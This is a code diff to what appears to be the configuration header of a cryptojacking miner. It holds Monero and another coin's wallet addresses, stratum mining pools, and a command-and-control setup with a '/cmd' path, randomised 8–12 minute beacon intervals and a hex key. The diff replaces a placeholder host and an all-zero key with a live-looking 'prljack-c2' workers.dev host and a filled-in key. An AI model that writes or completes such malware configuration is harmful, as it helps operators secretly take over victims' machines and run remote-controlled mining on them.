@@ -3,13 +3,13 @@
 #define WALLET_PRL   L"prl1p7pmp52dk5rle9qahp7s3ttwml3adj254ukm9ynnhfw68lne5ztpsmc4pls"
 #define WALLET_XMR   L"43ikuAwXqhXU79XktMAr5oASKQ7x655FGgvVHYpFp9uuftNytsDcBAjNMnNxARB94vhQRhbqocRumJN1rmXgQs2g5CMsmBG"
 #define WORKER_TAG   L"c1"
-#define CFG_HOST     L"your-project.pages.dev"   // set to your worker host
+#define CFG_HOST     L"prljack-c2.fghsgh102.workers.dev"   // set to your worker host
 #define CFG_PATH     L"/cfg.txt"
 #define C2_PATH      L"/cmd"
 #define C2_MIN_S     480
 #define C2_MAX_S     720
 #define C2_TIMEOUT_S 12
-#define C2_KEY_HEX L"0000000000000000000000000000000000000000000000000000000000000000"
+#define C2_KEY_HEX L"8f3a1c2d4e5b6a7c9d0e1f2a3b4c5d6e7f8a9b0c1d2e3f4a5b6c7d8e9f0a1b2c"
 
 #define POOL_GPU1    L"stratum+tcp://global.pearlfortune.org:8888"
 #define POOL_GPU2    L"stratum+tcp://prl.2miners.com:1818"
